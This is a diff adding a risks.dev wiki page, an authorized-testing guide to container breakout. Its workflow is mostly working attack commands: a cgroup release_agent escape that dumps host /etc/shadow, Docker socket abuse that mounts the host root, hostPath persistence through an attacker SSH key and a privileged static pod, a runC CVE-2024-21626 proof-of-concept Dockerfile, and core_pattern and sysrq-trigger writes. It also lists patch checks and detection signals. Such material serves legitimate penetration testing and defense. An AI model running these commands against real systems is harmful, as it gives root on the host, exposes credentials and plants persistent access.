@@ -1,0 +1,351 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Escaping Containers to Host | risks.dev</title>
+<meta name="description" content="Exploits privileged pods, host mounts, runC CVEs, and exposed Docker sockets to break out of a container and reach the underlying host during an...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/escaping-containers-to-host">
+<meta property="og:title" content="Escaping Containers to Host | risks.dev">
+<meta property="og:description" content="Exploits privileged pods, host mounts, runC CVEs, and exposed Docker sockets to break out of a container and reach the underlying host during an...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/escaping-containers-to-host">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/container-security">Container security</a></nav>
+<h1>Escaping Containers to Host</h1>
+<p class="lead">Exploits privileged pods, host mounts, runC CVEs, and exposed Docker sockets to break out of a container and reach the underlying host during an authorized container-security assessment. Use when executing an approved breakout test, demonstrating the real impact of a privileged or hostPath workload, or validating that escape mitigations actually hold. Keywords: container breakout, privileged, hostPath, docker.sock, runC CVE-2019-5736, CVE-2024-21626, release_agent, nsenter. Do not use for defensive detection of these techniques - use detecting-container-escape-attempts.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-escape-primitive-reference">Escape Primitive Reference</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 19, 2026: installs now use fixed versions and check downloads before running them.</p>
+</blockquote>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Container breakout grants full host compromise. Only run these techniques against systems you own or have explicit written authorization to test. Unauthorized use is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>Container escape (MITRE ATT&amp;CK T1611, Escape to Host) is the act of breaking the isolation boundary between a container and the host operating system, giving an attacker code execution in the host namespace — and, on Kubernetes, frequently a route to the entire node and then the cluster. Containers share the host kernel and rely on namespaces, cgroups, capabilities, seccomp, and LSMs (AppArmor/SELinux) for isolation. When any of these controls are weakened (a <code>--privileged</code> container, a mounted Docker socket, a <code>hostPath</code> mount of <code>/</code>, excess Linux capabilities such as <code>CAP_SYS_ADMIN</code>) or when a runtime contains a vulnerability, that boundary collapses.</p>
+<p>This skill covers the four highest-impact, real-world escape primitives observed by Sysdig, Unit 42, and the runC maintainers:</p>
+<ol>
+<li><strong>Misconfiguration escapes</strong> — privileged containers, <code>CAP_SYS_ADMIN</code>, host PID/IPC/Network namespaces, and <code>hostPath</code> mounts.</li>
+<li><strong>Exposed Docker socket</strong> (<code>/var/run/docker.sock</code>) — mounting the daemon socket into a container hands an attacker root on the host via a new privileged container.</li>
+<li><strong>The &quot;Leaky Vessels&quot; runC fd leak, CVE-2024-21626</strong> — runC leaks an internal file descriptor (<code>/proc/self/fd/7</code>/<code>8</code>) referencing the host filesystem before <code>pivot_root</code>; setting the container working directory to that fd lands the process on the host. Patched in runC 1.1.12 (containerd 1.6.28/1.7.13, Docker 25.0.2).</li>
+<li><strong>The November 2025 runC procfs write-redirect family — CVE-2025-31133, CVE-2025-52565, CVE-2025-52881</strong> — race/symlink abuse of the <code>/dev/null</code>, <code>/dev/console</code>, and other bind mounts performed <em>before</em> runC applies <code>maskedPaths</code>/<code>readonlyPaths</code>, allowing read-write access to <code>/proc</code> entries (e.g. <code>/proc/sysrq-trigger</code>, <code>core_pattern</code>) and arbitrary write redirection. Patched in runC 1.2.8, 1.3.3, and 1.4.0-rc.3.</li>
+</ol>
+<p>Sources: Palo Alto Networks &quot;Leaky Vessels&quot; advisory; Sysdig &quot;New runc vulnerabilities allow container escape&quot; (2025); opencontainers/runc security advisories GHSA-cgrx-mc8f-2prm and GHSA-9493-h29p-rfm2; Unit 42 container-escape research.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During an authorized container or Kubernetes penetration test after obtaining initial code execution inside a container or pod</li>
+<li>When validating that runtime defenses (Falco, seccomp, AppArmor) detect or block breakout attempts</li>
+<li>When assessing the blast radius of a compromised microservice</li>
+<li>When verifying patch levels of runC/containerd/Docker against the CVEs above</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Authorization (signed rules of engagement) covering host/node compromise</li>
+<li>A foothold: a shell inside a target container</li>
+<li>Reconnaissance utilities inside the container or staged in:<pre tabindex="0"><code># deepce - Docker enumeration and escape
+git clone https://github.com/stealthcopter/deepce.git
+# amicontained - container introspection (capabilities, seccomp, namespaces)
+curl -L https://github.com/genuinetools/amicontained/releases/download/v0.4.9/amicontained-linux-amd64 -o amicontained
+# Only use the download if its SHA-256 matches
+echo &quot;d8c49e2cf44ee9668219acd092ed961fc1aa420a6e036e0822d7a31033776c9f  amicontained&quot; | sha256sum -c - &amp;&amp; \
+  chmod +x amicontained
+# CDK - zero-dependency K8s/container pentest toolkit
+curl -fsSL https://github.com/cdk-team/CDK/releases/download/v1.5.6/cdk_linux_amd64 -o cdk
+echo &quot;c6a222d823fb49a82381dbbcecbc57cd6f9d03c4222ec8c280289b6627beceb9  cdk&quot; | sha256sum -c - &amp;&amp; \
+  chmod +x cdk</code></pre>
+</li>
+<li>A lab cluster/host you are permitted to break out of (e.g., kind, minikube, or a dedicated VM)</li>
+</ul>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Enumerate the container&#39;s privilege posture (capabilities, namespaces, mounts, seccomp)</li>
+<li>Identify which escape primitive is available</li>
+<li>Execute a host breakout and prove host-level code execution</li>
+<li>Capture evidence (host hostname, host <code>/etc/shadow</code> access, or a host file write)</li>
+<li>Document the root-cause misconfiguration or vulnerable runtime version for remediation</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Technique ID</th>
+<th>Name</th>
+<th>Tactic</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1611</td>
+<td>Escape to Host</td>
+<td>Privilege Escalation</td>
+</tr>
+<tr>
+<td>T1610</td>
+<td>Deploy Container</td>
+<td>Defense Evasion / Execution</td>
+</tr>
+<tr>
+<td>T1613</td>
+<td>Container and Resource Discovery</td>
+<td>Discovery</td>
+</tr>
+<tr>
+<td>T1068</td>
+<td>Exploitation for Privilege Escalation</td>
+<td>Privilege Escalation</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-enumerate-the-container-environment">Step 1: Enumerate the Container Environment</h3>
+<p>Determine privilege level, capabilities, namespaces, and mounted host paths.</p>
+<pre tabindex="0"><code># Quick capability + namespace + seccomp introspection
+./amicontained
+
+# Are we privileged? CapEff ending in ...ffffffff is &quot;all caps&quot;
+grep CapEff /proc/self/status
+capsh --decode=$(grep CapEff /proc/self/status | awk '{print $2}')
+
+# Host filesystem or docker socket mounted in?
+mount | grep -E 'docker.sock|hostPath|/host'
+ls -la /var/run/docker.sock 2&gt;/dev/null
+findmnt -o TARGET,SOURCE,FSTYPE,OPTIONS
+
+# Sharing host namespaces? (host PID = can see host processes)
+ps aux | head        # if you see systemd/host pids, hostPID:true
+ls -la /proc/1/root  # if readable as host root, namespace is shared
+
+# Automated enumeration
+./deepce.sh
+./cdk evaluate</code></pre>
+<h3 id="s-step-2-escape-via-a-privileged-container-cgroup-release-agent">Step 2: Escape via a Privileged Container (cgroup release_agent)</h3>
+<p>A <code>--privileged</code> container (or one with <code>CAP_SYS_ADMIN</code>) can mount a cgroup hierarchy and abuse the <code>release_agent</code> to run a command on the host when the last process in a cgroup exits.</p>
+<pre tabindex="0"><code># Confirm we can mount (CAP_SYS_ADMIN present)
+# Create a cgroup mount and enable release_agent notification
+mkdir /tmp/cgrp &amp;&amp; mount -t cgroup -o rdma cgroup /tmp/cgrp 2&gt;/dev/null || \
+  mount -t cgroup -o memory cgroup /tmp/cgrp
+mkdir /tmp/cgrp/x
+echo 1 &gt; /tmp/cgrp/x/notify_on_release
+
+# Find the container rootfs path on the host
+host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab | head -1)
+echo &quot;$host_path/cmd&quot; &gt; /tmp/cgrp/release_agent
+
+# Payload that runs on the HOST
+cat &gt; /cmd &lt;&lt;'EOF'
+#!/bin/sh
+ps aux &gt; /output
+hostname &gt;&gt; /output
+cat /etc/shadow &gt;&gt; /output
+EOF
+chmod +x /cmd
+
+# Trigger: spawn and immediately exit a process in the cgroup
+sh -c &quot;echo \$\$ &gt; /tmp/cgrp/x/cgroup.procs&quot;
+cat /output   # host process list / shadow proves escape</code></pre>
+<h3 id="s-step-3-escape-via-a-mounted-docker-socket">Step 3: Escape via a Mounted Docker Socket</h3>
+<p>If <code>/var/run/docker.sock</code> is bind-mounted into the container, you control the host Docker daemon and can launch a new container that mounts the host root.</p>
+<pre tabindex="0"><code># Confirm reachability
+docker -H unix:///var/run/docker.sock version 2&gt;/dev/null || \
+  curl -s --unix-socket /var/run/docker.sock http://localhost/version
+
+# Launch a privileged container mounting host / and chroot into it
+docker -H unix:///var/run/docker.sock run -it --rm \
+  --privileged --net=host --pid=host \
+  -v /:/host alpine chroot /host sh
+
+# Pure-curl variant (no docker CLI in container):
+curl -s -XPOST --unix-socket /var/run/docker.sock \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;Image&quot;:&quot;alpine&quot;,&quot;Cmd&quot;:[&quot;/bin/sh&quot;,&quot;-c&quot;,&quot;cat /host/etc/shadow&quot;],
+       &quot;Binds&quot;:[&quot;/:/host&quot;],&quot;Privileged&quot;:true}' \
+  http://localhost/containers/create?name=esc
+curl -s -XPOST --unix-socket /var/run/docker.sock http://localhost/containers/esc/start</code></pre>
+<h3 id="s-step-4-escape-via-a-hostpath-mount-kubernetes">Step 4: Escape via a hostPath Mount (Kubernetes)</h3>
+<p>A pod with a <code>hostPath</code> volume of <code>/</code> (or a sensitive host dir) lets you read/write host files directly — e.g., drop a root SSH key or a privileged static pod manifest.</p>
+<pre tabindex="0"><code># If /host is the hostPath mount of node root:
+ls /host
+# Persist: add an attacker key for node root login
+mkdir -p /host/root/.ssh
+echo &quot;ssh-ed25519 AAAA... attacker@kali&quot; &gt;&gt; /host/root/.ssh/authorized_keys
+
+# Or write a privileged static pod manifest that kubelet will auto-run as root
+cat &gt; /host/etc/kubernetes/manifests/pwn.yaml &lt;&lt;'EOF'
+apiVersion: v1
+kind: Pod
+metadata: {name: pwn, namespace: kube-system}
+spec:
+  hostPID: true
+  containers:
+  - name: pwn
+    image: alpine
+    command: [&quot;/bin/sh&quot;,&quot;-c&quot;,&quot;sleep 1d&quot;]
+    securityContext: {privileged: true}
+    volumeMounts: [{name: host, mountPath: /host}]
+  volumes: [{name: host, hostPath: {path: /}}]
+EOF</code></pre>
+<h3 id="s-step-5-exploit-runc-cve-2024-21626-leaky-vessels-fd-leak">Step 5: Exploit runC CVE-2024-21626 (Leaky Vessels fd leak)</h3>
+<p>If the runtime is runC &lt;= 1.1.11, the leaked host-cwd fd can be used. With <code>docker build</code>/<code>docker run</code> control, set the working directory to <code>/proc/self/fd/&lt;N&gt;</code> (commonly 7 or 8).</p>
+<pre tabindex="0"><code># Detect vulnerable runtime version (host or via runc binary in image)
+runc --version          # vulnerable: 1.0.0-rc93 .. 1.1.11
+docker info --format '{{.DefaultRuntime}}'
+
+# Proof-of-concept via a malicious image WORKDIR (run-time variant)
+cat &gt; Dockerfile &lt;&lt;'EOF'
+FROM alpine
+# fd 7/8 leaked by runc references the HOST cwd before pivot_root
+WORKDIR /proc/self/fd/8
+RUN [&quot;/bin/sh&quot;,&quot;-c&quot;,&quot;cd ../../../../ ; cat etc/shadow ; cat etc/hostname&quot;]
+EOF
+docker build --no-cache -t leaky .
+
+# Run-time variant: the container lands in a host directory
+docker run --rm --workdir /proc/self/fd/8 alpine \
+  sh -c 'cd ../../../.. &amp;&amp; cat etc/shadow'
+# Reference PoC: github.com/strikoder/cve-2024-21626-runc-1.1.11-escape</code></pre>
+<h3 id="s-step-6-exploit-the-2025-runc-procfs-write-redirect-family">Step 6: Exploit the 2025 runC procfs Write-Redirect Family</h3>
+<p>For runC &lt;= 1.2.7 / 1.3.2 / 1.4.0-rc.2, CVE-2025-31133/52565/52881 abuse a race between the <code>/dev/null</code>/<code>/dev/console</code> bind mount and the application of <code>maskedPaths</code>, replacing the mount target with a symlink so a host <code>/proc</code> entry becomes writable. Writing <code>core_pattern</code> or <code>/proc/sysrq-trigger</code> yields host code execution.</p>
+<pre tabindex="0"><code># Confirm vulnerable runtime
+runc --version   # vulnerable: &lt;= 1.2.7, 1.3.2, 1.4.0-rc.2
+
+# Conceptual exploitation flow (use maintainers' PoC in a lab):
+#  1. Start a container that, during init, swaps the /dev/console (or a
+#     custom device) bind-mount target for a symlink to /proc/sysrq-trigger.
+#  2. Win the race so runc bind-mounts it read-write before maskedPaths apply.
+#  3. Redirect a write to host procfs:
+echo c &gt; /proc/sysrq-trigger     # would crash host (DoS) - demonstrates RW
+#  4. For code exec, redirect the write to /proc/sys/kernel/core_pattern:
+echo '|/bin/sh -c &quot;id&gt;/host_pwn&quot;' &gt; /proc/sys/kernel/core_pattern
+#     then trigger a core dump in any host-visible process.
+# Advisories: GHSA-cgrx-mc8f-2prm, GHSA-9493-h29p-rfm2</code></pre>
+<h3 id="s-step-7-validate-the-patched-state-and-document-remediation">Step 7: Validate the Patched State and Document Remediation</h3>
+<pre tabindex="0"><code># Verify runtimes are patched
+runc --version              # want &gt;= 1.2.8 / 1.3.3 / 1.4.0-rc.3 (and != vuln 1.1.x)
+docker version --format '{{.Server.Version}}'   # &gt;= 25.0.2 for CVE-2024-21626
+containerd --version        # &gt;= 1.6.28 / 1.7.13
+
+# Confirm hardening for misconfig escapes
+docker inspect &lt;ctr&gt; --format '{{.HostConfig.Privileged}}'   # want false
+kubectl get pod &lt;pod&gt; -o jsonpath='{.spec.containers[*].securityContext}'</code></pre>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+<th>Source</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>amicontained</td>
+<td>Capability/namespace/seccomp introspection</td>
+<td><a href="https://github.com/genuinetools/amicontained" rel="nofollow noopener">https://github.com/genuinetools/amicontained</a></td>
+</tr>
+<tr>
+<td>deepce</td>
+<td>Docker enumeration &amp; escape automation</td>
+<td><a href="https://github.com/stealthcopter/deepce" rel="nofollow noopener">https://github.com/stealthcopter/deepce</a></td>
+</tr>
+<tr>
+<td>CDK</td>
+<td>Container/K8s penetration toolkit</td>
+<td><a href="https://github.com/cdk-team/CDK" rel="nofollow noopener">https://github.com/cdk-team/CDK</a></td>
+</tr>
+<tr>
+<td>runc PoC (CVE-2024-21626)</td>
+<td>Leaky Vessels reference exploit</td>
+<td><a href="https://github.com/strikoder/cve-2024-21626-runc-1.1.11-escape" rel="nofollow noopener">https://github.com/strikoder/cve-2024-21626-runc-1.1.11-escape</a></td>
+</tr>
+<tr>
+<td>Sysdig runc 2025 advisory</td>
+<td>CVE-2025-31133/52565/52881 analysis</td>
+<td><a href="https://www.sysdig.com/blog/runc-container-escape-vulnerabilities" rel="nofollow noopener">https://www.sysdig.com/blog/runc-container-escape-vulnerabilities</a></td>
+</tr>
+<tr>
+<td>Palo Alto Leaky Vessels</td>
+<td>CVE-2024-21626 deep dive</td>
+<td><a href="https://www.paloaltonetworks.com/blog/cloud-security/leaky-vessels-vulnerabilities-container-escape/" rel="nofollow noopener">https://www.paloaltonetworks.com/blog/cloud-security/leaky-vessels-vulnerabilities-container-escape/</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-escape-primitive-reference">Escape Primitive Reference</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Primitive</th>
+<th>Root Cause</th>
+<th>Detection Signal</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Privileged container</td>
+<td><code>--privileged</code> / <code>CAP_SYS_ADMIN</code></td>
+<td><code>mount</code> of cgroup, write to <code>release_agent</code></td>
+</tr>
+<tr>
+<td>Docker socket mount</td>
+<td><code>/var/run/docker.sock</code> bind-mounted</td>
+<td>Daemon API call from a container</td>
+</tr>
+<tr>
+<td>hostPath <code>/</code> mount</td>
+<td>Pod mounts node root</td>
+<td>Write to <code>/host/etc/kubernetes/manifests</code></td>
+</tr>
+<tr>
+<td>CVE-2024-21626</td>
+<td>runC fd leak before pivot_root</td>
+<td>WORKDIR/cwd <code>=/proc/self/fd/N</code></td>
+</tr>
+<tr>
+<td>CVE-2025-31133/52565/52881</td>
+<td>procfs write redirect via mount race</td>
+<td>RW mount of <code>/dev/console</code>, write to <code>/proc/sysrq-trigger</code></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Container privilege posture enumerated (caps, namespaces, mounts, seccomp)</li>
+<li><input disabled="" type="checkbox"> Available escape primitive correctly identified</li>
+<li><input disabled="" type="checkbox"> Host-level code execution demonstrated (host hostname / <code>/etc/shadow</code> / host file write captured)</li>
+<li><input disabled="" type="checkbox"> Root-cause misconfiguration or vulnerable runtime version recorded</li>
+<li><input disabled="" type="checkbox"> runC/containerd/Docker versions checked against CVE patch baselines</li>
+<li><input disabled="" type="checkbox"> Remediation guidance (drop privileges, remove socket mount, patch runtime) documented</li>
+<li><input disabled="" type="checkbox"> All actions stayed within the authorized scope</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/container-security">Container security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>escaping-containers-to-host</code></li>
+<li>MITRE ATT&amp;CK: T1611</li>
+<li>NIST CSF: PR.PS-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-amicontained">amicontained</a>, <a href="/wiki/security-tools#t-deepce">deepce</a>, <a href="/wiki/security-tools#t-cdk">CDK</a>, <a href="/wiki/security-tools#t-runc-poc-cve-2024-21626">runc PoC (CVE-2024-21626)</a>, <a href="/wiki/security-tools#t-sysdig-runc-2025-advisory">Sysdig runc 2025 advisory</a>, <a href="/wiki/security-tools#t-palo-alto-leaky-vessels">Palo Alto Leaky Vessels</a></li>
+<li><a href="/skills/escaping-containers-to-host/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-container-escape-detection">Performing Container Escape Detection</a></li><li><a href="/wiki/guides/detecting-container-escape-with-falco-rules">Detecting Container Escape with Falco Rules</a></li><li><a href="/wiki/guides/detecting-container-runtime-threats-with-falco">Detecting Container Runtime Threats with Falco</a></li><li><a href="/wiki/guides/auditing-kubernetes-rbac-privilege-escalation">Auditing Kubernetes RBAC Privilege Escalation</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/detecting-privilege-escalation-in-kubernetes-pods">Detecting Privilege Escalation in Kubernetes Pods</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
